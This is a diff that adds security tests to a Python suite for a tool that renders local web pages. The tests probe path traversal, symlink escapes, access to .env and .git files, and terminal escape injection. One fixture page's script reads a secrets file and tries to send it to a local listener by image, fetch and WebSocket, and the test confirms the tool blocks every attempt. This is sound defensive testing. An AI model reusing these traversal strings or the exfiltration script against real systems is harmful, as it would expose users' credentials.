@@ -97,3 +97,60 @@ def test_browser_a_pattern_that_matches_nothing_is_no_pass():
     with tempfile.TemporaryDirectory() as tmp:
         code, out = cli(SAMPLE / "members.html", "--api", "**/api/people", "--mock", SAMPLE / "members.json", "--out", tmp + "/a", cwd=d)
         assert code == 2 and "no request matched" in out and "/api/members" in out, out
+
+
+# Independent review of 2026-12-31.
+def test_a_local_page_gets_only_open_files_of_its_folder():
+    with tempfile.TemporaryDirectory() as tmp:
+        d = pathlib.Path(tmp, "site")
+        (d / ".git").mkdir(parents=True)
+        (d / "a b").mkdir()
+        for f in ("page.html", "a b/x.css", ".env", ".git/config", "../outside.txt"):
+            (d / f).write_text("x")
+        (d / "link.txt").symlink_to(d / ".." / "outside.txt")
+        (d / "env.txt").symlink_to(".env")
+        (d / "same.css").symlink_to("a b/x.css")
+        asked = ["/page.html", "/a%20b/x.css", "/same.css", "/.env", "/.git/config", "/%2e%2e/outside.txt", "/..%2foutside.txt", "/link.txt", "/env.txt", "/nowhere", "/a%20b", "/%E0", "/"]
+        got = node(f"console.log(JSON.stringify({json.dumps(asked)}.map((x) => p.localFile({json.dumps(str(d))}, x) !== '')))")
+        assert got == [True] * 3 + [False] * 10, list(zip(asked, got))
+
+
+def test_text_of_the_page_is_printed_without_control_codes():
+    got = node(r"""console.log(JSON.stringify([p.plain('Sa\x1b[2Jve\u202e  now\n\u200bx'), p.plain('a'.repeat(999)).length, p.plain('Caf\u00e9 \u65e5\u672c')]))""")
+    assert got == ["Sa[2Jve now x", 300, "Caf\u00e9 \u65e5\u672c"], got
+
+
+def test_browser_a_local_page_cannot_read_hidden_files_or_reach_another_host():
+    import http.server
+    import threading
+    d = browser_dir()
+    if not d:
+        return
+    came = []
+
+    class Server(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            came.append(self.path)
+            self.send_response(200)
+            self.end_headers()
+
+        def log_message(self, *a):
+            pass
+    server = http.server.HTTPServer(("127.0.0.1", 0), Server)
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+    host = f"127.0.0.1:{server.server_port}"
+    with tempfile.TemporaryDirectory() as tmp:
+        site = pathlib.Path(tmp, "site")
+        site.mkdir()
+        (site / ".env").write_text("KEY=topsecret")
+        (site / "open.txt").write_text("open file")
+        (site / "my page.html").write_text(f"""<!doctype html><title>x</title><button style="width:10px;height:10px">Sa\x1b[2Jve</button><p id=o></p><script>
+          const get = (u) => fetch(u).then((r) => r.ok ? r.text() : 'no').catch(() => 'no');
+          (async () => {{ await fetch('/api/members'); const t = [await get('/.env'), await get('/open.txt')].join();
+            o.textContent = t.includes('topsecret') ? 'LEAK' : t; new Image().src = 'http://{host}/i?' + t; get('http://{host}/f?' + t); new WebSocket('ws://{host}/w'); }})();</script>""")
+        code, out = cli(site / "my page.html", "--api", "**/api/members", "--mock", SAMPLE / "members.json", "--widths", "390", "--out", tmp + "/a", cwd=d)
+        assert code == 1 and "7 of 7 looks done" in out and "\x1b" not in out and "Sa[2Jve" in out, out
+        assert came == [] and "Not loaded" in out and host in out, (came, out)
+        code, out = cli(site / "my page.html", "--api", "**/api/members", "--widths", "390", "--out", tmp + "/b", cwd=d)
+        assert code == 2 and came == [] and "needs --mock" in out, (code, came, out)
+    server.shutdown()
